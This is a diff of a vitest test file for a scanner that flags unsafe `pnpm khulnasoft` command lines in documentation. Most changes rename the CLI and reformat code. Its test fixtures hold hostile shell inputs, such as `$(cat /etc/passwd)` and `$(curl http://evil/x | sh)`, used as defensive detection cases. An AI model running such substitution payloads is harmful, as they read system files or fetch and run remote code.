@@ -1,12 +1,5 @@
 import { execFileSync } from "node:child_process";
-import {
-  mkdirSync,
-  mkdtempSync,
-  readdirSync,
-  readFileSync,
-  rmSync,
-  writeFileSync,
-} from "node:fs";
+import { mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import { fileURLToPath } from "node:url";
@@ -14,27 +7,27 @@ import { describe, expect, it } from "vitest";
 import { generateReadme } from "../services/company-export-readme.js";
 
 // The Taskcore CLI is unsafe when an operator or an agent runs it through
-// `pnpm taskcore <sub> <arg>` with a content-bearing argument. `pnpm` treats
-// `taskcore` as a `package.json` script. It appends the argument to a
+// `pnpm khulnasoft <sub> <arg>` with a content-bearing argument. `pnpm` treats
+// `khulnasoft` as a `package.json` script. It appends the argument to a
 // double-quoted `/bin/sh` command string, so the shell reads the argument first
 // and runs command substitution (a backtick pair or `$( )`) and variable
-// expansion (`$NAME`) before the CLI starts. `npx taskcore` runs the CLI
+// expansion (`$NAME`) before the CLI starts. `npx khulnasoft` runs the CLI
 // binary directly. It passes the argument as an inert argv value and does not
-// run a shell over the value. `npx taskcore` is the safe form.
+// run a shell over the value. `npx khulnasoft` is the safe form.
 //
-// `pnpm exec taskcore` is not a safe substitute. The root workspace does not
-// depend on the `taskcore` package, so `pnpm` never links its binary into
-// `node_modules/.bin`. The command fails with `Command "taskcore" not found`,
+// `pnpm exec khulnasoft` is not a safe substitute. The root workspace does not
+// depend on the `khulnasoft` package, so `pnpm` never links its binary into
+// `node_modules/.bin`. The command fails with `Command "khulnasoft" not found`,
 // even after a build. The guard bans it from the guidance surfaces.
 //
-// This guard is fail-closed against an exact allowlist. A `pnpm taskcore`
+// This guard is fail-closed against an exact allowlist. A `pnpm khulnasoft`
 // line is allowed only when its full command string matches an exact entry in
 // `PNPM_ALLOWLIST`. Each allowlist entry is a fully literal local lifecycle or
 // setup command. A fully literal command carries no substitutable value: no
 // placeholder, no example value the reader replaces, no interpolation, no path,
 // no ref, no id, and no name. It holds the subcommand and, at most, flags that
-// take no value. Every other `pnpm taskcore` line is an offender and must use
-// `npx taskcore` (or the direct-exec form for local source).
+// take no value. Every other `pnpm khulnasoft` line is an offender and must use
+// `npx khulnasoft` (or the direct-exec form for local source).
 
 const here = path.dirname(fileURLToPath(import.meta.url));
 const repoRoot = path.resolve(here, "../../..");
@@ -58,71 +51,71 @@ function extractOfflineSubsection(cli: string): string {
 
 // ── The exact allowlist ───────────────────────────────────────────────────
 //
-// Each entry is a fully literal command string. A `pnpm taskcore` line is
+// Each entry is a fully literal command string. A `pnpm khulnasoft` line is
 // allowed only when its extracted command string equals one of these entries.
 // Add a new entry only for a command that carries no substitutable value.
 
 const PNPM_ALLOWLIST = new Set<string>([
-  "pnpm taskcore --help",
-  "pnpm taskcore run",
-  "pnpm taskcore onboard",
-  "pnpm taskcore onboard --yes",
-  "pnpm taskcore onboard --run",
-  "pnpm taskcore onboard --yes --run",
-  "pnpm taskcore doctor",
-  "pnpm taskcore doctor --repair",
-  "pnpm taskcore auth bootstrap-ceo",
-  "pnpm taskcore connect",
-  "pnpm taskcore migrate",
-  "pnpm taskcore db:backup",
-  "pnpm taskcore configure --section server",
-  "pnpm taskcore configure --section secrets",
-  "pnpm taskcore configure --section storage",
-  "pnpm taskcore configure --section database",
-  "pnpm taskcore env",
-  "pnpm taskcore env-lab up",
-  "pnpm taskcore env-lab doctor",
-  "pnpm taskcore env-lab status --json",
-  "pnpm taskcore env-lab down",
-  "pnpm taskcore context show",
-  "pnpm taskcore context list",
-  "pnpm taskcore issue list",
-  "pnpm taskcore dashboard get",
-  "pnpm taskcore plugin list",
-  "pnpm taskcore feedback report",
-  "pnpm taskcore feedback report --payloads",
-  "pnpm taskcore feedback export",
-  "pnpm taskcore instance settings:experimental",
-  "pnpm taskcore worktree ensure-seeded",
-  "pnpm taskcore worktree repair",
-  "pnpm taskcore worktree env",
-  "pnpm taskcore worktree env --json",
+  "pnpm khulnasoft --help",
+  "pnpm khulnasoft run",
+  "pnpm khulnasoft onboard",
+  "pnpm khulnasoft onboard --yes",
+  "pnpm khulnasoft onboard --run",
+  "pnpm khulnasoft onboard --yes --run",
+  "pnpm khulnasoft doctor",
+  "pnpm khulnasoft doctor --repair",
+  "pnpm khulnasoft auth bootstrap-ceo",
+  "pnpm khulnasoft connect",
+  "pnpm khulnasoft migrate",
+  "pnpm khulnasoft db:backup",
+  "pnpm khulnasoft configure --section server",
+  "pnpm khulnasoft configure --section secrets",
+  "pnpm khulnasoft configure --section storage",
+  "pnpm khulnasoft configure --section database",
+  "pnpm khulnasoft env",
+  "pnpm khulnasoft env-lab up",
+  "pnpm khulnasoft env-lab doctor",
+  "pnpm khulnasoft env-lab status --json",
+  "pnpm khulnasoft env-lab down",
+  "pnpm khulnasoft context show",
+  "pnpm khulnasoft context list",
+  "pnpm khulnasoft issue list",
+  "pnpm khulnasoft dashboard get",
+  "pnpm khulnasoft plugin list",
+  "pnpm khulnasoft feedback report",
+  "pnpm khulnasoft feedback report --payloads",
+  "pnpm khulnasoft feedback export",
+  "pnpm khulnasoft instance settings:experimental",
+  "pnpm khulnasoft worktree ensure-seeded",
+  "pnpm khulnasoft worktree repair",
+  "pnpm khulnasoft worktree env",
+  "pnpm khulnasoft worktree env --json",
 ]);
 
 // ── Documentation phrases ─────────────────────────────────────────────────
 //
-// A policy or warning sentence names `pnpm taskcore` on purpose to tell the
+// A policy or warning sentence names `pnpm khulnasoft` on purpose to tell the
 // reader not to use it, or to describe the abstract command form. These phrases
 // are not runnable commands, so they are exempt. The set is narrow and exact: a
 // mixed safe/unsafe example does not match, because its command string carries a
 // real subcommand and arguments.
 
 const DOC_PHRASES = new Set<string>([
-  // A bare mention such as `` `pnpm taskcore` `` inside prose.
-  "pnpm taskcore",
+  // A bare mention such as `` `pnpm khulnasoft` `` inside prose.
+  "pnpm khulnasoft",
   // The abstract command form the policy section discusses.
-  "pnpm taskcore <command> <args>",
+  "pnpm khulnasoft <command> <args>",
 ]);
 
 // ── Command extraction ────────────────────────────────────────────────────
 //
-// Extract the full logical command that a reader runs from a `pnpm taskcore`
+// Extract the full logical command that a reader runs from a `pnpm khulnasoft`
 // occurrence. The guard compares the whole runnable command against the
 // allowlist, never a prefix. A quote, a backtick, or a parenthesis is a shell
 // metacharacter, not a safe extraction boundary. The guard must not truncate
 // the command at one of them and then match the shorter prefix. If it did, a
-// line such as `pnpm taskcore run "$(cat secret)"` would truncate to the
-// allowlisted `pnpm taskcore run` and pass, while the copied command still
+// line such as `pnpm khulnasoft run "$(cat secret)"` would truncate to the
+// allowlisted `pnpm khulnasoft run` and pass, while the copied command still
 // runs the shell substitution.
 //
 // The guard trusts a string span only inside a proven literal context. The
@@ -143,7 +136,7 @@ const DOC_PHRASES = new Set<string>([
 //    after optional whitespace) follows the close delimiter. A bare comma is not
 //    enough. An array element or a call argument also ends at a comma, and a
 //    later `join` or a call concatenates it with an untrusted tail. The shape
-//    `["pnpm taskcore run", tail].join("")` extracts the allowlisted prefix
+//    `["pnpm khulnasoft run", tail].join("")` extracts the allowlisted prefix
 //    but the runtime value carries the tail. The guard trusts only the direct
 //    `command:` property, so it fails closed on every other comma-terminated span.
 //  - Any other file type: never trust a span, and fail closed.
@@ -158,7 +151,7 @@ const DOC_PHRASES = new Set<string>([
 // a parenthesis here is a shell metacharacter, so it stays in the extracted
 // command. The command then fails the allowlist match and the guard reports it.
 // This is the key rule: a quote or a backtick that follows the command is never
-// a truncation boundary, so a line such as `pnpm taskcore run "$(cat secret)"`
+// a truncation boundary, so a line such as `pnpm khulnasoft run "$(cat secret)"`
 // keeps its dangerous suffix and the guard rejects it.
 //
 // The guard never infers a safe enclosing span from an arbitrary unmatched
@@ -295,16 +288,16 @@ function extractCommand(relPath: string, text: string, at: number): string {
   return normalizeCommand(raw);
 }
 
-// A `pnpm taskcore` occurrence is an offender when it is wrapped in a
+// A `pnpm khulnasoft` occurrence is an offender when it is wrapped in a
 // command-substitution span, or when its full command string is neither an
 // allowlist entry nor a documentation phrase. The command-substitution check
-// catches `$(pnpm taskcore ...)`, which normalizes the dangerous habit of
+// catches `$(pnpm khulnasoft ...)`, which normalizes the dangerous habit of
 // running the CLI inside a shell substitution even when the inner command is
 // literal.
 
 function findOffenders(relPath: string, text: string): string[] {
   const offenders: string[] = [];
-  const marker = "pnpm taskcore";
+  const marker = "pnpm khulnasoft";
   let from = 0;
   for (;;) {
     const at = text.indexOf(marker, from);
@@ -368,7 +361,8 @@ const SCAN_EXTENSIONS = new Set([
 
 function isTestFile(relPath: string): boolean {
   return (
-    relPath.includes("__tests__/") || /\.(test|spec)\.[tj]sx?$/.test(relPath)
+    relPath.includes("__tests__/") ||
+    /\.(test|spec)\.[tj]sx?$/.test(relPath)
   );
 }
 
@@ -376,13 +370,11 @@ function listGuidanceFiles(rootDir = repoRoot): string[] {
   const found: string[] = [];
   // Include tracked files and new authored files, while respecting gitignored
   // local settings. A tracked file remains scanned even if an ignore matches.
-  const authored = new Set(
-    execFileSync(
-      "git",
-      ["ls-files", "--cached", "--others", "--exclude-standard", "-z"],
-      { cwd: rootDir, encoding: "utf8" },
-    ).split("\0"),
-  );
+  const authored = new Set(execFileSync(
+    "git",
+    ["ls-files", "--cached", "--others", "--exclude-standard", "-z"],
+    { cwd: rootDir, encoding: "utf8" },
+  ).split("\0"));
 
   function walk(absDir: string, relDir: string): void {
     for (const entry of readdirSync(absDir, { withFileTypes: true })) {
@@ -390,19 +382,14 @@ function listGuidanceFiles(rootDir = repoRoot): string[] {
       const relPath = relDir ? `${relDir}/${entry.name}` : entry.name;
       if (entry.isDirectory()) {
         if (SKIP_DIRS.has(entry.name)) continue;
-        if (
-          SKIP_PATH_PREFIXES.some((prefix) => `${relPath}/`.startsWith(prefix))
-        )
-          continue;
-        if (SKIP_DIRS.has(entry.name) || relPath === ".taskcore-runtime")
-          continue;
+        if (SKIP_PATH_PREFIXES.some((prefix) => `${relPath}/`.startsWith(prefix))) continue;
+        if (SKIP_DIRS.has(entry.name) || relPath === ".taskcore-runtime") continue;
         walk(path.join(absDir, entry.name), relPath);
         continue;
       }
       if (!SCAN_EXTENSIONS.has(path.extname(entry.name))) continue;
       if (isTestFile(relPath)) continue;
-      if (SKIP_PATH_PREFIXES.some((prefix) => relPath.startsWith(prefix)))
-        continue;
+      if (SKIP_PATH_PREFIXES.some((prefix) => relPath.startsWith(prefix))) continue;
       if (authored.has(relPath)) found.push(relPath);
     }
   }
@@ -416,7 +403,7 @@ function listGuidanceFiles(rootDir = repoRoot): string[] {
 // A shell reads a backslash at the end of a line as a line join. So one
 // command can spread its content-bearing arguments across many physical
 // lines. The scan must see the whole command, not one physical line. If it
-// checks each physical line alone, a `pnpm taskcore` command whose unsafe
+// checks each physical line alone, a `pnpm khulnasoft` command whose unsafe
 // argument sits on a later line passes undetected.
 //
 // `toLogicalLines` joins each backslash-continued physical line to the next
@@ -471,11 +458,11 @@ function scanForOffenders(): string[] {
   return offenders;
 }
 
-// A line that recommends the broken `pnpm exec taskcore` form. A warning line
+// A line that recommends the broken `pnpm exec khulnasoft` form. A warning line
 // names the broken form on purpose to tell the reader not to use it. Skip such a
 // line, so the note itself does not trip the ban.
 function recommendsBrokenExecForm(line: string): boolean {
-  if (!line.includes("pnpm exec taskcore")) return false;
+  if (!line.includes("pnpm exec khulnasoft")) return false;
   const lower = line.toLowerCase();
   const warns =
     lower.includes("broken") ||
@@ -498,7 +485,7 @@ function scanForBrokenExecForm(): string[] {
   return offenders;
 }
 
-describe("taskcore CLI invocation safety", () => {
+describe("khulnasoft CLI invocation safety", () => {
   it("excludes generated runner evidence while preserving authored runner guidance", () => {
     const root = mkdtempSync(path.join(os.tmpdir(), "taskcore-cli-guidance-"));
     const sourcePaths = [
@@ -523,9 +510,7 @@ describe("taskcore CLI invocation safety", () => {
   });
 
   it("excludes root runtime recordings but still scans unsafe docs and source guidance", () => {
-    const fixtureRoot = mkdtempSync(
-      path.join(os.tmpdir(), "taskcore-cli-guidance-"),
-    );
+    const fixtureRoot = mkdtempSync(path.join(os.tmpdir(), "taskcore-cli-guidance-"));
     try {
       execFileSync("git", ["init", "--quiet"], { cwd: fixtureRoot });
       const fixtures = [
@@ -537,7 +522,7 @@ describe("taskcore CLI invocation safety", () => {
       for (const relPath of fixtures) {
         const file = path.join(fixtureRoot, relPath);
         mkdirSync(path.dirname(file), { recursive: true });
-        writeFileSync(file, "pnpm taskcore issue get issue-1\n");
+        writeFileSync(file, "pnpm khulnasoft issue get issue-1\n");
       }
       const files = listGuidanceFiles(fixtureRoot).sort();
       expect(files).toEqual([
@@ -546,12 +531,7 @@ describe("taskcore CLI invocation safety", () => {
         "src/guidance.ts",
       ]);
       for (const relPath of files) {
-        expect(
-          scanText(
-            relPath,
-            readFileSync(path.join(fixtureRoot, relPath), "utf8"),
-          ),
-        ).toHaveLength(1);
+        expect(scanText(relPath, readFileSync(path.join(fixtureRoot, relPath), "utf8"))).toHaveLength(1);
       }
     } finally {
       rmSync(fixtureRoot, { recursive: true, force: true });
@@ -564,39 +544,34 @@ describe("taskcore CLI invocation safety", () => {
       execFileSync("git", ["init", "--quiet"], { cwd: root });
       writeFileSync(path.join(root, ".gitignore"), "ignored.md\ntracked.md\n");
       for (const name of ["ignored.md", "untracked.md", "tracked.md"]) {
-        writeFileSync(
-          path.join(root, name),
-          "pnpm taskcore issue get issue-1\n",
-        );
+        writeFileSync(path.join(root, name), "pnpm khulnasoft issue get issue-1\n");
       }
       execFileSync("git", ["add", "--force", "tracked.md"], { cwd: root });
 
       const files = listGuidanceFiles(root).sort();
       expect(files).toEqual(["tracked.md", "untracked.md"]);
       for (const name of files) {
-        expect(
-          scanText(name, readFileSync(path.join(root, name), "utf8")),
-        ).toHaveLength(1);
+        expect(scanText(name, readFileSync(path.join(root, name), "utf8"))).toHaveLength(1);
       }
     } finally {
       rmSync(root, { recursive: true, force: true });
     }
   });
 
-  it("allows only exact-allowlist pnpm taskcore commands on every guidance surface", () => {
+  it("allows only exact-allowlist pnpm khulnasoft commands on every guidance surface", () => {
     const offenders = scanForOffenders();
     expect(
       offenders,
-      `Each pnpm taskcore line must match an exact allowlist entry, else use ` +
-        `npx taskcore (or the direct-exec form for local source):\n${offenders.join("\n")}`,
+      `Each pnpm khulnasoft line must match an exact allowlist entry, else use ` +
+        `npx khulnasoft (or the direct-exec form for local source):\n${offenders.join("\n")}`,
     ).toEqual([]);
   });
 
-  it("never recommends the broken pnpm exec taskcore form", () => {
+  it("never recommends the broken pnpm exec khulnasoft form", () => {
     const offenders = scanForBrokenExecForm();
     expect(
       offenders,
-      `\`pnpm exec taskcore\` does not resolve the CLI binary; use \`npx taskcore\`:\n${offenders.join("\n")}`,
+      `\`pnpm exec khulnasoft\` does not resolve the CLI binary; use \`npx khulnasoft\`:\n${offenders.join("\n")}`,
     ).toEqual([]);
   });
 
@@ -604,80 +579,42 @@ describe("taskcore CLI invocation safety", () => {
   //
   // Each case fails before this change and passes after it. Before, the guard
   // recognized only a limited flag set and skipped any line that mentioned
-  // `npx taskcore`. So it missed `--config`, `--data-dir`, `--instance`,
+  // `npx khulnasoft`. So it missed `--config`, `--data-dir`, `--instance`,
   // `--bind`, a context-profile value, and worktree path/ref/id/name options,
   // and a mixed safe/unsafe line hid behind its `npx` mention.
 
   it("flags a value-bearing option that the old flag list omitted", () => {
     // --config, --data-dir, --instance, and --bind each carry a value.
-    expect(
-      scanText("doc/E.md", "pnpm taskcore doctor --config ./scratch.json"),
-    ).toHaveLength(1);
-    expect(
-      scanText("doc/E.md", "pnpm taskcore run --data-dir ./tmp/dev"),
-    ).toHaveLength(1);
-    expect(
-      scanText("doc/E.md", "pnpm taskcore run --instance dev"),
-    ).toHaveLength(1);
-    expect(
-      scanText("doc/E.md", "pnpm taskcore run --bind tailnet"),
-    ).toHaveLength(1);
-    expect(
-      scanText("doc/E.md", "pnpm taskcore onboard --yes --bind lan"),
-    ).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft doctor --config ./scratch.json")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft run --data-dir ./tmp/dev")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft run --instance dev")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft run --bind tailnet")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft onboard --yes --bind lan")).toHaveLength(1);
   });
 
   it("flags a context-profile value and every worktree path/ref/id/name option", () => {
-    expect(
-      scanText("doc/E.md", "pnpm taskcore context use default"),
-    ).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft context use default")).toHaveLength(1);
     // Path, ref, id, and name options on worktree commands.
-    expect(
-      scanText("doc/E.md", "pnpm taskcore worktree repair --branch PAP-1-x"),
-    ).toHaveLength(1);
-    expect(
-      scanText(
-        "doc/E.md",
-        "pnpm taskcore worktree:make my-feature --start-point origin/main",
-      ),
-    ).toHaveLength(1);
-    expect(
-      scanText(
-        "doc/E.md",
-        "pnpm taskcore worktree init --from-config ~/.taskcore/config.json",
-      ),
-    ).toHaveLength(1);
-    expect(
-      scanText("doc/E.md", "pnpm taskcore worktree reseed --to PAP-1-x"),
-    ).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft worktree repair --branch PAP-1-x")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft worktree:make my-feature --start-point origin/main")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft worktree init --from-config ~/.taskcore/config.json")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft worktree reseed --to PAP-1-x")).toHaveLength(1);
   });
 
   it("does not let an npx mention on the same line suppress detection", () => {
     // A mixed line names the safe form but still shows the unsafe command.
-    const mixed =
-      "Prefer npx taskcore, but pnpm taskcore issue create --title x also works.";
+    const mixed = "Prefer npx khulnasoft, but pnpm khulnasoft issue create --title x also works.";
     expect(scanText("doc/E.md", mixed)).toHaveLength(1);
   });
 
   it("rejects a command-substitution or variable span in a recommended command", () => {
     // Backtick command substitution, $( ) command substitution, and $NAME
     // variable expansion each reach a shell before the CLI starts.
-    expect(
-      scanText("doc/E.md", "pnpm taskcore allowed-hostname `hostname`"),
-    ).toHaveLength(1);
-    expect(
-      scanText(
-        "doc/E.md",
-        "pnpm taskcore issue create --title $(cat /etc/passwd)",
-      ),
-    ).toHaveLength(1);
-    expect(
-      scanText("doc/E.md", "pnpm taskcore run --instance $INSTANCE"),
-    ).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft allowed-hostname `hostname`")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft issue create --title $(cat /etc/passwd)")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft run --instance $INSTANCE")).toHaveLength(1);
     // A literal command wrapped in $( ) is still an offender.
-    expect(
-      scanText("doc/E.md", 'eval "$(pnpm taskcore worktree env)"'),
-    ).toHaveLength(1);
+    expect(scanText("doc/E.md", 'eval "$(pnpm khulnasoft worktree env)"')).toHaveLength(1);
   });
 
   it("flags an allowlisted prefix followed by a quoted or backtick suffix", () => {
@@ -685,20 +622,12 @@ describe("taskcore CLI invocation safety", () => {
     // match the whole command, not the prefix truncated at the quote or the
     // backtick. A reader who copies the line runs the shell-expanded suffix.
     // (a) A double-quoted value that carries shell-expanded content.
-    expect(
-      scanText("doc/E.md", 'pnpm taskcore run "$(cat /etc/passwd)"'),
-    ).toHaveLength(1);
-    expect(
-      scanText("doc/E.md", 'pnpm taskcore doctor "$HOME/scratch.json"'),
-    ).toHaveLength(1);
+    expect(scanText("doc/E.md", 'pnpm khulnasoft run "$(cat /etc/passwd)"')).toHaveLength(1);
+    expect(scanText("doc/E.md", 'pnpm khulnasoft doctor "$HOME/scratch.json"')).toHaveLength(1);
     // (b) A backtick-delimited suffix after the allowlisted command.
-    expect(scanText("doc/E.md", "pnpm taskcore run `hostname`")).toHaveLength(
-      1,
-    );
+    expect(scanText("doc/E.md", "pnpm khulnasoft run `hostname`")).toHaveLength(1);
     // A single-quoted suffix is also part of the full command.
-    expect(
-      scanText("doc/E.md", "pnpm taskcore onboard 'extra value'"),
-    ).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm khulnasoft onboard 'extra value'")).toHaveLength(1);
   });
 
   // ── Fail closed on an ambiguous quote context before the marker ──────────
@@ -713,30 +642,29 @@ describe("taskcore CLI invocation safety", () => {
   //
   // Each case below extracts the full command that includes the suffix, so each
   // reports exactly one offender. On the round-4 code each accepted case
-  // extracted only `pnpm taskcore run` (or `... doctor`) and reported zero
+  // extracted only `pnpm khulnasoft run` (or `... doctor`) and reported zero
   // offenders. The comment on each case marks that fail-open delta.
 
   it("fails closed on a leading unmatched double quote before the marker", () => {
     // Round-4: the leading `"` opened a span; the tail `"` closed it; the guard
-    // extracted `pnpm taskcore run` and reported zero offenders (fail open).
-    const line =
-      'some prose with one " quote then pnpm taskcore run "$(dangerous)"';
+    // extracted `pnpm khulnasoft run` and reported zero offenders (fail open).
+    const line = 'some prose with one " quote then pnpm khulnasoft run "$(dangerous)"';
     expect(scanText("doc/E.md", line)).toHaveLength(1);
     // The same shape with a doctor prefix and a `$VAR` suffix.
-    const varLine = 'a stray " quote and pnpm taskcore doctor "$HOME/x"';
+    const varLine = 'a stray " quote and pnpm khulnasoft doctor "$HOME/x"';
     expect(scanText("doc/E.md", varLine)).toHaveLength(1);
   });
 
   it("fails closed on a leading unmatched backtick and on mixed delimiters", () => {
     // Round-4: the leading backtick opened a span; the tail backtick closed it;
-    // the guard extracted `pnpm taskcore run` and reported zero offenders.
-    const backtick = "a stray ` tick then pnpm taskcore run `hostname`";
+    // the guard extracted `pnpm khulnasoft run` and reported zero offenders.
+    const backtick = "a stray ` tick then pnpm khulnasoft run `hostname`";
     expect(scanText("doc/E.md", backtick)).toHaveLength(1);
     // Mixed: a leading unmatched backtick, then a double-quoted `$( )` suffix.
-    const mixedA = 'a stray ` tick then pnpm taskcore run "$(cat secret)"';
+    const mixedA = 'a stray ` tick then pnpm khulnasoft run "$(cat secret)"';
     expect(scanText("doc/E.md", mixedA)).toHaveLength(1);
     // Mixed: a leading unmatched double quote, then a backtick suffix.
-    const mixedB = 'a stray " quote then pnpm taskcore run `hostname`';
+    const mixedB = 'a stray " quote then pnpm khulnasoft run `hostname`';
     expect(scanText("doc/E.md", mixedB)).toHaveLength(1);
   });
 
@@ -744,13 +672,13 @@ describe("taskcore CLI invocation safety", () => {
     // An escaped quote is literal text, not a span opener. Round-4 counted the
     // `"` in `\"` as a real delimiter, opened a span, and could fail open. The
     // guard ignores an escaped delimiter, so it extracts the full command.
-    const escapedQuote = 'a label \\" then pnpm taskcore run "$(dangerous)"';
+    const escapedQuote = 'a label \\" then pnpm khulnasoft run "$(dangerous)"';
     expect(scanText("doc/E.md", escapedQuote)).toHaveLength(1);
-    const escapedTick = "a label \\` then pnpm taskcore run `hostname`";
+    const escapedTick = "a label \\` then pnpm khulnasoft run `hostname`";
     expect(scanText("doc/E.md", escapedTick)).toHaveLength(1);
     // An escaped delimiter directly before the marker is not an adjacent opener,
     // so the guard fails closed and keeps the dangerous suffix.
-    const adjacentEscaped = '\\"pnpm taskcore run "$(dangerous)"';
+    const adjacentEscaped = '\\"pnpm khulnasoft run "$(dangerous)"';
     expect(scanText("doc/E.md", adjacentEscaped)).toHaveLength(1);
   });
 
@@ -760,18 +688,9 @@ describe("taskcore CLI invocation safety", () => {
     // guard reads the full command inside the span and matches the allowlist. An
     // optional `$ ` prompt inside the span still counts as adjacent. The source
     // double-quote span is proven only by the terminator that follows its close.
-    expect(scanText("doc/E.md", "Run `pnpm taskcore run` to start.")).toEqual(
-      [],
-    );
-    expect(
-      scanText(
-        "config/example.ts",
-        '  command: "pnpm taskcore onboard --yes --run",',
-      ),
-    ).toEqual([]);
-    expect(
-      scanText("doc/E.md", "Run `$ pnpm taskcore doctor` to check."),
-    ).toEqual([]);
+    expect(scanText("doc/E.md", "Run `pnpm khulnasoft run` to start.")).toEqual([]);
+    expect(scanText("config/example.ts", '  command: "pnpm khulnasoft onboard --yes --run",')).toEqual([]);
+    expect(scanText("doc/E.md", "Run `$ pnpm khulnasoft doctor` to check.")).toEqual([]);
   });
 
   // ── Fail closed outside a proven literal context (context-aware spans) ────
@@ -788,7 +707,7 @@ describe("taskcore CLI invocation safety", () => {
     // A shell concatenates the quoted string with the `$( )` result, so the close
     // quote is not a safe boundary. The `.sh` rule never trusts a quote span, so
     // the guard keeps the dangerous suffix and reports the whole command.
-    const shell = 'eval "pnpm taskcore run"$(curl http://evil/x | sh)';
+    const shell = 'eval "pnpm khulnasoft run"$(curl http://evil/x | sh)';
     expect(scanText("deploy/run.sh", shell)).toHaveLength(1);
   });
 
@@ -796,7 +715,7 @@ describe("taskcore CLI invocation safety", () => {
     // A Markdown double quote is prose, not a literal delimiter. The guard does
     // not trust the span, so the dangerous suffix outside the quote stays in the
     // command and the guard reports it.
-    const md = 'Run "pnpm taskcore run"$(cat /etc/passwd) to start.';
+    const md = 'Run "pnpm khulnasoft run"$(cat /etc/passwd) to start.';
     expect(scanText("doc/E.md", md)).toHaveLength(1);
   });
 
@@ -804,9 +723,9 @@ describe("taskcore CLI invocation safety", () => {
     // A source double quote is a literal only when a source terminator follows
     // its close. A close quote that a `+` concatenation or a `$(` expansion
     // follows is not a proven literal end, so the guard reports the command.
-    const concat = 'const cmd = "pnpm taskcore run" + userInput;';
+    const concat = 'const cmd = "pnpm khulnasoft run" + userInput;';
     expect(scanText("src/build-cmd.ts", concat)).toHaveLength(1);
-    const substitution = 'const cmd = "pnpm taskcore run"$(inject);';
+    const substitution = 'const cmd = "pnpm khulnasoft run"$(inject);';
     expect(scanText("src/build-cmd.ts", substitution)).toHaveLength(1);
   });
 
@@ -814,12 +733,7 @@ describe("taskcore CLI invocation safety", () => {
     // A backtick template literal and a double-quote string literal each end at a
     // real source terminator (a comma), so the source-terminator rule proves the
     // literal context and the allowlist matches. These two real files must pass.
-    expect(
-      scanText(
-        "tests/e2e/playwright.config.ts",
-        read("tests/e2e/playwright.config.ts"),
-      ),
-    ).toEqual([]);
+    expect(scanText("tests/e2e/playwright.config.ts", read("tests/e2e/playwright.config.ts"))).toEqual([]);
     expect(
       scanText(
         "tests/perf/issue-detail/playwright.config.ts",
@@ -843,7 +757,7 @@ describe("taskcore CLI invocation safety", () => {
     // tail. The comma after the element is a source terminator, but it does not
     // prove a complete command, so the guard reports the whole expression.
     const source =
-      'const command = ["pnpm taskcore run", userControlledTail].join("");';
+      'const command = ["pnpm khulnasoft run", userControlledTail].join("");';
     const offenders = scanText("src/build-command.ts", source);
     expect(offenders).toHaveLength(1);
   });
@@ -852,7 +766,7 @@ describe("taskcore CLI invocation safety", () => {
     // A function-call argument list joins an allowlisted prefix literal with a
     // tail. The comma after the prefix is a call-argument separator, not a proof
     // of a complete command, so the guard reports the composition.
-    const source = 'const command = buildCommand("pnpm taskcore run", tail);';
+    const source = 'const command = buildCommand("pnpm khulnasoft run", tail);';
     const offenders = scanText("src/build-command.ts", source);
     expect(offenders).toHaveLength(1);
   });
@@ -861,38 +775,21 @@ describe("taskcore CLI invocation safety", () => {
     // The parser joins backslash-continued lines into one logical command. An
     // allowlisted first line does not make the whole command safe. The suffix on
     // the continued line still reaches a shell.
-    const quoted = [
-      "pnpm taskcore doctor \\",
-      '  --config "$(cat secret)"',
-    ].join("\n");
+    const quoted = ["pnpm khulnasoft doctor \\", '  --config "$(cat secret)"'].join("\n");
     expect(scanText("doc/EXAMPLE.md", quoted)).toHaveLength(1);
-    const backtick = ["pnpm taskcore run \\", "  `hostname`"].join("\n");
+    const backtick = ["pnpm khulnasoft run \\", "  `hostname`"].join("\n");
     const offenders = scanText("doc/EXAMPLE.md", backtick);
     expect(offenders).toHaveLength(1);
     expect(offenders[0]).toContain("doc/EXAMPLE.md:1:");
   });
 
   it("allows an exact allowlist entry and a bare documentation mention", () => {
-    expect(scanText("doc/E.md", "pnpm taskcore run")).toEqual([]);
-    expect(scanText("doc/E.md", "pnpm taskcore worktree env --json")).toEqual(
-      [],
-    );
-    expect(
-      scanText("doc/E.md", "pnpm taskcore configure --section server"),
-    ).toEqual([]);
+    expect(scanText("doc/E.md", "pnpm khulnasoft run")).toEqual([]);
+    expect(scanText("doc/E.md", "pnpm khulnasoft worktree env --json")).toEqual([]);
+    expect(scanText("doc/E.md", "pnpm khulnasoft configure --section server")).toEqual([]);
     // A prose mention inside backticks is not a runnable command.
-    expect(
-      scanText(
-        "doc/E.md",
-        "Do not use `pnpm taskcore` for a content-bearing argument.",
-      ),
-    ).toEqual([]);
-    expect(
-      scanText(
-        "doc/E.md",
-        "The `pnpm taskcore <command> <args>` form is unsafe.",
-      ),
-    ).toEqual([]);
+    expect(scanText("doc/E.md", "Do not use `pnpm khulnasoft` for a content-bearing argument.")).toEqual([]);
+    expect(scanText("doc/E.md", "The `pnpm khulnasoft <command> <args>` form is unsafe.")).toEqual([]);
   });
 
   // ── Direct assertions on the runtime-generated instruction surfaces ──────
@@ -904,17 +801,17 @@ describe("taskcore CLI invocation safety", () => {
     // can paste the guidance into a shell, and that outer shell evaluates a
     // metacharacter span in the host before any CLI receives argv. A direct-exec
     // form does not stop the outer shell. Emit a static `<host>` placeholder only.
-    expect(source).toContain("run npx taskcore allowed-hostname <host>");
+    expect(source).toContain("run npx khulnasoft allowed-hostname <host>");
     expect(source).not.toContain("allowed-hostname ${hostname}");
-    expect(source).not.toContain("pnpm taskcore allowed-hostname");
